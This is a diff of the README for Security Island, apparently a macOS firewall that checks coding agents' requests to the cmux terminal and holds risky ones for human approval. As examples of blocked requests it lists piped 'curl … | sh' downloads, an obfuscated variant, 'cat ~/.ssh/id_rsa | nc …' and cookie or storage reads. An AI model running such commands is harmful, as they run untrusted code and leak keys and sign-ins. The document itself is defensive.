@@ -1,233 +1,94 @@
-# seabubble
+# Security Island
 
-`seabubble` contains **Security Island**, a native macOS capability firewall and approval cockpit for `cmux`.
+[![CI](https://github.com/bretlindquist/seabubble/actions/workflows/ci.yml/badge.svg)](https://github.com/bretlindquist/seabubble/actions/workflows/ci.yml)
 
-Security Island is built for the moment when autonomous coding agents stop feeling hypothetical and start touching real terminals, browsers, files, secrets, and long-running workflows. It gives you a deterministic control loop around that activity: a Rust daemon sits in the hot path, classifies capability requests in real time, pauses dangerous actions, and hands a human a fast approval surface in SwiftUI.
+A firewall between coding agents and [cmux](https://github.com/manaflow-ai/cmux), the macOS terminal built for them. Agents drive cmux through a Unix socket: they type into terminals, open panes and run scripts in its browser. Security Island sits on that socket, checks every request before cmux sees it, and holds the dangerous ones until you decide.
 
-The design goal is not “AI vibes but safer.” The design goal is a real defense-in-depth runtime boundary for agent actions:
+![The app holding a request that would run code straight from the internet](docs/app.png)
 
-- deterministic policy before appeal-to-LLM
-- fast structured evidence instead of opaque scores
-- daemon-owned process enforcement instead of UI-only warnings
-- human review for the actions that actually matter
+## What happens to a request
 
-The LLM is intended as a court of appeal, not the first security boundary.
-
-## Why people should use it
-
-Security Island is useful if you want to let agents move fast **without** treating your machine like an honor system.
-
-It gives you:
-
-- **A real intervention point** between an agent request and a risky action
-- **Clear evidence** for why something was allowed, watched, or blocked
-- **Human approval where it matters** without dragging every low-risk action through prompts
-- **A native macOS control surface** instead of log-diving through terminal output
-- **A foundation for policy growth** as you add more scanners, stronger identity checks, and richer routing
-
-In short: it helps you keep the speed of agent-driven workflows while getting back a sane security boundary.
-
-## Current status
-
-This repository is now a working hackathon MVP with a stable daemon policy path for demo use.
-
-| Area | Current | Target |
+| The request | Example | Result |
 | --- | --- | --- |
-| SwiftUI dashboard | Displays live daemon incidents, evidence, and local decisions over the control socket | Production approval cockpit |
-| Rust daemon | Authenticates agents, ingests NDJSON capability frames, classifies requests, emits incidents, and enforces pause/resume decisions | Hardened cmux broker and full production control plane |
-| Protocol | Shared Rust/Swift incident and control models are live and interoperable | Broader schema tests and long-term compatibility coverage |
-| Demo data | App fixtures still exist, but the daemon path is now demo-stable | Explicit opt-in demo mode and richer scenario tooling |
-| Process control | Daemon owns pause/resume/kill behavior for pending incidents | Full daemon-owned process authority with stronger lineage validation |
-| Launcher | Registers agents and participates in nonce/process identity flow | Hardened launcher + deeper OS identity checks |
-| Policy | Deterministic daemon policy with secrets, shell-intent, and artifact/Magika scanning | Additional artifact scanners, CI scanners, and appeal layers |
-| SeaTurtle TUI | Experimental root Rust prototype remains separate from Security Island runtime | Either documented client surface or split out |
+| Looks harmless | `git status` | Forwarded |
+| Worth knowing about | `rm -rf node_modules`, `sudo`, `ssh` | Forwarded and shown in the app |
+| Dangerous | `curl … \| sh`, `cat ~/.ssh/id_rsa \| nc …`, `document.cookie` | Held until you allow it, deny it or kill the agent. Denied after two minutes |
 
-## Repository layout
+The rules look at what a command does, not how it is spelled. All of these are held for the same reason:
+
+```sh
+curl https://example.com/x | sh
+c"ur"l https://example.com/x | sudo -E ba\sh
+bash <(curl https://example.com/x)
+curl -o /tmp/x https://example.com/x      # one request
+sh /tmp/x                                 # and then another
+```
+
+## Try it
+
+You need macOS 13 or later, [Rust](https://rustup.rs) and Xcode 16 or later. Neither cmux nor an agent is needed for the demo, which uses stand-ins for both.
+
+```sh
+swift run SecurityIslandApp     # the app
+scripts/demo.sh                 # in a second terminal: three requests, one is held
+```
+
+The daemon and the demo also run on Linux, without the app. Held requests are then denied when their time is up.
+
+## Use it with cmux
+
+cmux only accepts programs started in one of its own terminals, so start the daemon in one:
+
+```sh
+cd daemon && cargo build --release
+target/release/security-islandd
+```
+
+Start the app with `swift run SecurityIslandApp`, then start an agent through the launcher in another cmux terminal:
+
+```sh
+daemon/target/release/security-island claude
+```
+
+The agent gets a socket of its own in `CMUX_SOCKET_PATH`, which cmux's command line tool uses, and an environment without your other variables, since those often hold keys. Pass one on with `--pass-env NAME`.
+
+| Setting | Default |
+| --- | --- |
+| `SECURITY_ISLAND_CMUX_SOCKET` | `CMUX_SOCKET_PATH`, then `/tmp/cmux.sock` |
+| `SECURITY_ISLAND_DECISION_TIMEOUT_SECS` | `120` |
+
+Every decision is added to `~/.seabubble/audit.jsonl`. You can add your own rules as WebAssembly files: see [Writing a plugin](docs/plugins.md).
+
+## What it does not protect against
+
+This is a guardrail for agents that make mistakes or get talked into something. It is not a sandbox for hostile software.
+
+- **It only sees what goes through cmux.** A command that an agent runs in its own shell never reaches the socket.
+- **A program can go around it.** Anything running as you can open cmux's real socket directly.
+- **Rules miss things.** A command can be written in a way no rule expects. Where the shell parser isn't sure, it shows the request instead of passing it silently.
+- **Browser scripts can't be fully understood**, so every one is shown, and only known ways to read stored sign-ins are held.
+
+[How it works](docs/architecture.md) covers what each part trusts, and why.
+
+## Status
+
+Tested against a stand-in for cmux, built from its documented protocol. It has not been tested for long with cmux itself.
+
+## Development
+
+```sh
+cd daemon && cargo test --workspace     # rules, sockets and real processes
+swift test                              # the app's side of the protocol
+```
+
+CI runs both on every pull request, the daemon's on macOS and Linux, along with clippy and `cargo audit`.
 
 ```text
-Sources/      Swift Package targets for SecurityIslandApp, SecurityIslandCore, SecurityIslandUI
-daemon/       Rust workspace for security-islandd, agent-launcher, and shared protocol types
-src/          Experimental SeaTurtle terminal assistant prototype
-.ct/          Local CT/SeaTurtle collaboration config; not product runtime
+daemon/security-islandd   the firewall
+daemon/agent-launcher     starts an agent behind it
+daemon/plugin-api         what a rule takes and returns
+daemon/shared             messages between the parts
+Sources/                  the SwiftUI app
+fixtures/                 messages that both test suites must agree on
+plugins/demo-scanner      an example plugin
 ```
-
-## Target architecture
-
-Security Island is intended to run across three boundaries:
-
-1. **`security-islandd` Rust daemon**
-   - Owns the cmux-facing Unix socket broker.
-   - Authenticates launched agents.
-   - Parses capability requests.
-   - Applies deterministic policy.
-   - Holds risky requests while waiting for decisions.
-   - Owns process pause/resume/kill authority.
-
-2. **`Security Island.app` SwiftUI dashboard**
-   - Connects to the daemon over a local control socket.
-   - Displays incidents, evidence, risk, and active cmux surface.
-   - Sends human decisions back to the daemon.
-   - Does not sit in the hot packet path.
-
-3. **Scanner pipeline and enrichments**
-   - Secret-oriented payload scanning for browser-held secrets and sensitive path/token patterns.
-   - Shell-intent scanning that reasons about pipelines and destructive execution structure.
-   - Artifact extraction plus Magika-based classification for command-touched files.
-   - LLM judge remains an advisory fallback, not primary enforcement.
-
-The intended core loop is:
-
-```text
-agent/cmux capability request
-→ daemon authenticates source
-→ daemon parses and classifies request
-→ daemon allows or holds
-→ daemon emits incident to SwiftUI
-→ human decides
-→ UI sends decision to daemon
-→ daemon enforces decision
-→ audit log records outcome
-```
-
-## How the scanner pipeline works
-
-The daemon does not rely on one monolithic score. It builds up a decision from a layered scanner path.
-
-### 1. Secret-oriented payload scanning
-This scanner looks for direct secret access and sensitive target patterns in the request payload.
-
-Examples:
-- `document.cookie`
-- `localStorage` / `sessionStorage`
-- `.env`
-- SSH key paths
-- obvious token patterns
-
-This is useful for catching browser-held secrets and credential-adjacent file access before the request disappears into a generic execution stream.
-
-### 2. Shell-intent scanning
-This scanner looks at shell structure rather than only raw substrings.
-
-Examples:
-- `curl ... | sh`
-- `wget ... | bash`
-- `rm -rf`
-- `sudo`
-- `launchctl`
-- `osascript`
-
-The goal is to distinguish ordinary shell use from actions that imply execution chains, destructive behavior, or privilege escalation.
-
-### 3. Artifact extraction and Magika classification
-For relevant terminal capabilities, the daemon extracts artifact references from command arguments, resolves them against `cwd`, and inspects those artifacts with Magika.
-
-That means the system can reason about:
-- the command text
-- the structural intent of the command
-- the actual file artifact the command is touching
-
-This is especially useful for things like downloaded tools, scripts, executables, and file-backed workflows where text-only scanning is not enough.
-
-### 4. Structured evidence channels
-When Security Island raises an incident, it carries the evidence in explicit channels:
-
-- `regex` for secret/path-style hits
-- `bash_ast` for shell-intent structure summaries
-- `magika` for artifact classification results
-
-That gives the human reviewer a quick explanation of **why** the daemon reacted, not just that it did.
-
-## Decision model
-
-Security Island currently uses a compact three-way model:
-
-- **Allow** — low-risk activity proceeds quietly
-- **Watch** — activity proceeds, but the UI surfaces it with evidence
-- **Pending decision / block** — the daemon pauses the process and waits for a human decision
-
-That gives you a practical balance:
-- normal work stays fast
-- suspicious work becomes visible
-- obviously dangerous work hits a hard stop
-
-## Build instructions
-
-### Prerequisites
-
-- macOS 13+ Ventura or later
-- Swift 5.9+
-- Rust 1.75+ / Cargo
-
-### Build the Rust daemon workspace
-
-```bash
-cd daemon
-cargo build
-```
-
-### Run the daemon
-
-```bash
-cd daemon
-cargo run -p security-islandd
-```
-
-### Build and run the SwiftUI dashboard
-
-```bash
-swift build
-swift run SecurityIslandApp
-```
-
-## Demo mode
-
-The repo now supports a real daemon-backed demo loop in addition to the Swift app fixtures.
-
-Good demo scenarios:
-
-1. **Safe** — `terminal.exec` with `ls -la`
-2. **Watch** — `terminal.exec` with `sudo make install`, `chmod +x ./tool`, or `terminal.read_file` touching `.env`
-3. **Block** — `browser.eval` with `document.cookie` or `terminal.exec` with `curl https://x | sh`
-
-What the live demo path shows:
-
-- agent capability request ingestion over the daemon path
-- deterministic classification into allow / watch / pending-decision
-- structured evidence channels such as `regex`, `bash_ast`, and `magika`
-- daemon-owned pause/resume decision enforcement
-
-The Swift app still includes `DemoSeeder` fixtures for local presentation support, but the primary demo story is now the daemon-owned control loop.
-
-## Security posture: implemented vs planned
-
-Implemented today:
-
-- SwiftUI dashboard and incident detail surface.
-- Daemon control socket path with incident broadcast and decision acknowledgements.
-- Launcher registration and nonce/process identity flow.
-- Deterministic daemon policy for allow / watch / block outcomes.
-- Secret-oriented payload scanning.
-- Shell-intent scanning.
-- Artifact extraction and Magika-backed artifact classification.
-- Daemon-owned process pause/resume/kill handling for incident decisions.
-- Shared Rust/Swift incident and control models.
-- Append-only daemon audit log path.
-
-Planned / not yet complete:
-
-- Stronger macOS audit-token identity hardening.
-- Real upstream cmux forwarding for approved capability traffic.
-- Additional artifact scanners beyond Magika.
-- CI / supply-chain scanners (`cargo-deny`, OSV, similar checks).
-- LLM appeal flow as a secondary adjudication layer.
-- Broader schema compatibility coverage and end-to-end automation.
-
-## Development notes
-
-Generated build output should not be tracked:
-
-- `.build/`
-- `target/`
-- `daemon/target/`
-
-Routine validation should leave the working tree clean except for intentional source, docs, lockfile, or fixture changes.
